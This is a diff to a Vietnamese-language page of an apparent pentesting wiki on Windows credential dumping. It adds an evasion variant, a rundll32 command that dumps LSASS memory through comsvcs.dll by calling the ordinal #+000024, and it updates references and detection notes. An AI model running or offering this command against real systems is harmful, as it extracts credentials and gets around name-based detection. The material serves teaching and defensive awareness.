@@ -96,6 +96,12 @@ rundll32.exe C:\Windows\System32\comsvcs.dll MiniDump <lsass pid> lsass.dmp full
 
 **Bạn có thể tự động hóa quy trình này bằng** [**lssasy**](https://github.com/Hackndo/lsassy).
 
+**Gọi dựa trên số thứ tự:** `rundll32.exe` có thể gọi cùng một hàm xuất của `comsvcs.dll` bằng `#+000024` thay vì ghi tên `MiniDump`. Trong trường hợp được báo cáo, `tasklist` và `find` đã xác định PID của LSASS. Điều này thay đổi dòng lệnh, chứ không thay đổi quyền truy cập cần thiết để kết xuất LSASS. Tệp đầu ra không nhất thiết phải có phần mở rộng `.dmp`.<sup>[[19]](#references)</sup>
+
+```cmd
+rundll32.exe C:\Windows\System32\comsvcs.dll,#+000024 <lsass_pid> C:\Windows\Temp\lsass.dmp full
+```
+
 ### <span class="translation-source-anchor" id="dumping-lsass-with-task-manager"></span>**Dump lsass bằng Trình quản lý tác vụ**
 
 1. Nhấp chuột phải vào Thanh tác vụ rồi nhấp vào Trình quản lý tác vụ
@@ -559,9 +565,6 @@ NCryptSignHash(...)
 - Cảnh báo khi có **bản kết xuất bộ nhớ Chrome** hoặc truy cập bộ nhớ liên tiến trình đáng ngờ.
 - Điều tra các lời nhắc **mã PIN khôi phục Google Password Manager** lặp lại hoặc việc thiết lập lại bất ngờ.
 - Hãy nhớ rằng **`signCount`** của WebAuthn thường không hữu ích với passkey đã đồng bộ vì giá trị này có thể không đổi, khiến việc phát hiện bản sao theo cách truyền thống kém hiệu quả.
-
-
-
 ## <span class="translation-source-anchor" id="references"></span>Tài liệu tham khảo
 
 - [1] [Unit 42 – Điều tra các chiến dịch kéo dài nhiều năm nhắm vào những lĩnh vực có giá trị cao mà không bị phát hiện](https://unit42.paloaltonetworks.com/cl-unk-1068-targets-critical-sectors/)
@@ -581,5 +584,5 @@ NCryptSignHash(...)
 - [15] [Microsoft Learn: Bảo vệ và quản lý thông tin xác thực](https://learn.microsoft.com/en-us/windows-server/security/credentials-protection-and-management/credentials-protection-and-management)
 - [16] [S12 DumpNTDS.cpp](https://github.com/S12cybersecurity/HandleRedirect/blob/main/DumpNTDS/DumpNTDS/DumpNTDS.cpp)
 - [17] [VMkatz - các đầu vào được hỗ trợ và hướng dẫn bắt đầu nhanh](https://github.com/nikaiw/VMkatz)
-- [18] [0xdf - HTB: Trạm kiểm soát](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
-{{#include ../../banners/hacktricks-training.md}}
+- [18] [0xdf - HTB: Điểm kiểm tra](https://0xdf.gitlab.io/2026/10/24/htb-checkpoint.html)
+- [19] [Unit 42 – QUIC và Covert: RAT mới được hỗ trợ bởi HTTP/3 nhắm mục tiêu vào các chính phủ Đông Nam Á](https://unit42.paloaltonetworks.com/custom-rats-target-southeast-asia-governments)
